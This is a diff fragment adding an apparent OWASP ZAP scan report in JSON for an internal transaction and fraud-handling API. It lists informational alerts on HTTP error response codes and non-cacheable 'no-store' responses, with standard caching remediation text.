+					"desc": "<p>A response code of 400 was returned by the server.</p><p>This may indicate that the application is failing to handle unexpected input correctly.</p><p>Raised by the 'Alert on HTTP Response Code Error' script</p>",
+					"instances":[ 
+						{
+							"id": "49",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "31",
+							"uri": "http://transaction-service:8080/api/v1/transactions/380690206647062638",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/380690206647062638",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "13",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin?limit=50&cursor=cursor",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin (cursor,limit)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "12",
+							"uri": "http://transaction-service:8080/api/v1/transactions/agent",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/agent",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "403",
+							"otherinfo": ""
+						},
+						{
+							"id": "60",
+							"uri": "http://transaction-service:8080/api/v1/transactions/client",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/client",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2385",
+							"uri": "http://transaction-service:8080/api/v1/transactions/global-view?clientId=&type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/global-view (clientId,dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2384",
+							"uri": "http://transaction-service:8080/api/v1/transactions/global-view?=&type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "65",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/resolve",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/resolve ()({action,note})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2377",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						}
+					],
+					"count": "9",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "56"
+				},
+				{
+					"pluginid": "10049",
+					"alertRef": "10049-1",
+					"alert": "Non-Storable Content",
+					"name": "Non-Storable Content",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>The response contents are not storable by caching components such as proxy servers. If the response does not contain sensitive, personal or user-specific information, it may benefit from being stored and cached, to improve performance.</p>",
+					"instances":[ 
+						{
+							"id": "3",
+							"uri": "http://transaction-service:8080/api/v1/transactions?clientId=zap-client-20260405201221",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions (clientId)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "7",
+							"uri": "http://transaction-service:8080/api/v1/transactions/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "8",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "9",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/resolve",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/resolve ()({action,note})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "4",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						}
+					],
+					"count": "5",
+					"systemic": true,
+					"solution": "<p>The content may be marked as storable by ensuring that the following conditions are satisfied:</p><p>The request method must be understood by the cache and defined as being cacheable (\"GET\", \"HEAD\", and \"POST\" are currently defined as cacheable)</p><p>The response status code must be understood by the cache (one of the 1XX, 2XX, 3XX, 4XX, or 5XX response classes are generally understood)</p><p>The \"no-store\" cache directive must not appear in the request or response header fields</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"private\" response directive must not appear in the response</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"Authorization\" header field must not appear in the request, unless the response explicitly allows it (using one of the \"must-revalidate\", \"public\", or \"s-maxage\" Cache-Control response directives)</p><p>In addition to the conditions above, at least one of the following conditions must also be satisfied by the response:</p><p>It must contain an \"Expires\" header field</p><p>It must contain a \"max-age\" response directive</p><p>For \"shared\" caches such as \"proxy\" caches, it must contain a \"s-maxage\" response directive</p><p>It must contain a \"Cache Control Extension\" that allows it to be cached</p><p>It must have a status code that is defined as cacheable by default (200, 203, 204, 206, 300, 301, 404, 405, 410, 414, 501).</p>",
+					"otherinfo": "",
+					"reference": "<p>https://datatracker.ietf.org/doc/html/rfc7234</p><p>https://datatracker.ietf.org/doc/html/rfc7231</p><p>https://www.w3.org/Protocols/rfc2616/rfc2616-sec13.html</p>",
+					"cweid": "524",
+					"wascid": "13",
+					"sourceid": "1"
+				}
+			]
+		}
+	],
+	"sequences":[
+	]
+
+}
